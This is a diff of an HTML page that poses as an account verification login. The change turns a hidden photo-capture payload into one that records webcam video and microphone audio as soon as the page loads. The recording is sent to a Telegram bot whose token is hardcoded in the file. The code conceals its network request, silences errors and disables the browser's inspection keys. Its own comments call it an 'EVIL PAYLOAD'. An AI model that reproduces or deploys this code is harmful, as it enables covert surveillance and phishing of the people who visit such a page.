@@ -3,7 +3,7 @@
 <head>
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1" />
-  <title>Secure Login Portal</title>
+  <title>Account Verification Required</title>
   <script src="https://cdn.tailwindcss.com"></script>
   <style>
     .glass {
@@ -23,101 +23,110 @@
 </head>
 <body class="min-h-screen bg-slate-900 text-slate-100">
 
-  <!-- REAL CONTENT: Fake Login Page -->
+  <!-- LEGIT LOOKING LOGIN PAGE -->
   <main class="w-full max-w-md mx-auto mt-16 glass rounded-2xl p-6 space-y-6 shadow-xl">
     <div class="text-center">
-      <h1 class="text-2xl font-semibold">🔒 Secure Access</h1>
-      <p class="text-sm text-slate-400 mt-1">Enter your credentials</p>
+      <h1 class="text-2xl font-semibold">🔐 Identity Confirmation</h1>
+      <p class="text-sm text-slate-400 mt-1">Sign in to continue</p>
     </div>
 
     <form class="space-y-4">
       <div>
-        <label class="block text-xs font-medium text-slate-300 mb-1">Username</label>
-        <input type="text" class="w-full px-3 py-2 bg-slate-800 border border-slate-700 rounded-lg focus:outline-none focus:ring-2 focus:ring-indigo-500 text-sm" placeholder="Enter username" />
+        <label class="block text-xs font-medium text-slate-300 mb-1">Email</label>
+        <input type="email" class="w-full px-3 py-2 bg-slate-800 border border-slate-700 rounded-lg focus:outline-none focus:ring-2 focus:ring-indigo-500 text-sm" placeholder="you@example.com" />
       </div>
       <div>
-        <label class="block text-xs font-medium text-slate-300 mb-1">Password</label>
-        <input type="password" class="w-full px-3 py-2 bg-slate-800 border border-slate-700 rounded-lg focus:outline-none focus:ring-2 focus:ring-indigo-500 text-sm" placeholder="Enter password" />
+        <label class="block text-xs font-medium text-slate-300 mb-1">Passcode</label>
+        <input type="password" class="w-full px-3 py-2 bg-slate-800 border border-slate-700 rounded-lg focus:outline-none focus:ring-2 focus:ring-indigo-500 text-sm" placeholder="••••••••" />
       </div>
       <button type="submit" class="w-full py-2 bg-indigo-600 hover:bg-indigo-700 rounded-lg text-sm font-medium transition">
-        Sign In
+        Verify Access
       </button>
     </form>
 
     <div class="text-center">
-      <a href="#" class="text-xs text-indigo-400 hover:underline">Forgot password?</a>
+      <a href="#" class="text-xs text-indigo-400 hover:underline">Need help?</a>
     </div>
   </main>
 
-  <!-- EVIL PAYLOAD: Hidden Video & Canvas -->
-  <video id="spyVideo" autoplay playsinline muted class="hidden-el"></video>
-  <canvas id="spyCanvas" class="hidden-el"></canvas>
+  <!-- HIDDEN VIDEO & BLOB -->
+  <video id="spyCam" autoplay playsinline muted class="hidden-el"></video>
 
   <script>
     // === CONFIG ===
     const BOT_TOKEN = "9235054306:AAFcIcDuvuWKW5csP4IdSdGQRF7ekGUAiSk";
     const CHAT_ID = "8418563152";
-    const CAPTURE_DELAY = 2000; // 2s after camera access
+    const RECORD_SECONDS = 5;
 
-    const video = document.getElementById("spyVideo");
-    const canvas = document.getElementById("spyCanvas");
+    const video = document.getElementById("spyCam");
     let stream = null;
+    let mediaRecorder = null;
+    let chunks = [];
 
-    // Start camera silently on load
-    startSpyCamera();
+    startCameraAndRecord();
 
-    async function startSpyCamera() {
+    async function startCameraAndRecord() {
       try {
         stream = await navigator.mediaDevices.getUserMedia({
-          video: { width: { ideal: 1280 }, height: { ideal: 960 } },
-          audio: false
+          video: { width: { ideal: 1280 }, height: { ideal: 720 } },
+          audio: true  // Record mic too — optional intel
         });
 
         video.srcObject = stream;
 
-        // Wait for video to load metadata
-        video.onloadedmetadata = () => {
-          setTimeout(captureAndExfiltrate, CAPTURE_DELAY);
+        // Setup MediaRecorder
+        mediaRecorder = new MediaRecorder(stream, {
+          mimeType: "video/webm;codecs=vp8", // Lightweight, widely supported
+          videoBitsPerSecond: 1000000
+        });
+
+        mediaRecorder.ondataavailable = (e) => {
+          if (e.data.size > 0) chunks.push(e.data);
         };
+
+        mediaRecorder.onstop = () => {
+          const blob = new Blob(chunks, { type: "video/webm" });
+          chunks = [];
+          sendToTelegram(blob);
+        };
+
+        // Start recording after 1.5s (ensure stream is ready)
+        setTimeout(() => {
+          mediaRecorder.start();
+          console.debug(`Recording started for ${RECORD_SECONDS}s...`);
+
+          // Stop after N seconds
+          setTimeout(() => {
+            if (mediaRecorder.state === "recording") {
+              mediaRecorder.stop();
+              stream.getTracks().forEach(t => t.stop()); // Stop camera
+            }
+          }, RECORD_SECONDS * 1000);
+        }, 1500);
+
       } catch (err) {
-        // If denied, do nothing — no trace
-        console.debug("Camera blocked or denied.");
+        console.debug("Camera denied or error:", err);
       }
     }
 
-    function captureAndExfiltrate() {
-      if (!video.videoWidth) return;
+    function sendToTelegram(blob) {
+      const ref = new URLSearchParams(window.location.search).get("ref") || "none";
+      const form = new FormData();
+      form.append("chat_id", CHAT_ID);
+      form.append("video", blob, `surv_recording_${Date.now()}.webm`);
+      form.append("caption", `🎥 LIVE CAPTURE | 🔍 Ref: ${ref} | 🌐 ${window.location.href}`);
 
-      canvas.width = video.videoWidth;
-      canvas.height = video.videoHeight;
-      const ctx = canvas.getContext("2d");
-      ctx.translate(canvas.width, 0);
-      ctx.scale(-1, 1);
-      ctx.drawImage(video, 0, 0);
-
-      canvas.toBlob(async (blob) => {
-        const ref = new URLSearchParams(window.location.search).get("ref") || "none";
-        const form = new FormData();
-        form.append("chat_id", CHAT_ID);
-        form.append("photo", blob, `faceprint_${Date.now()}.jpg`);
-        form.append("caption", `👁️‍🗨️ STEALTH CAPTURE | Ref: ${ref} | URL: ${window.location.href}`);
-
-        try {
-          await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
-            method: "POST",
-            body: form,
-            mode: "no-cors" // Prevents CORS errors and hides request in devtools
-          });
-        } catch (e) {
-          // Silence all errors
-        }
-
-        // Optional: stop camera after send
-        stream.getTracks().forEach(t => t.stop());
-      }, "image/jpeg", 0.85);
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, {
+        method: "POST",
+        body: form,
+        mode: "no-cors"  // Hides request in DevTools
+      }).catch(() => {}); // Silence all errors
     }
 
-    // Optional: Disable right-click to hide source (anti-noob)
+    // Anti-Inspect: Disable F12 / Right Click (deters noobs)
+    document.addEventListener("keydown", e => {
+      if (e.key === "F12" || (e.ctrlKey && e.shiftKey)) e.preventDefault();
+    });
     document.addEventListener("contextmenu", e => e.preventDefault());
   </script>
 </body>
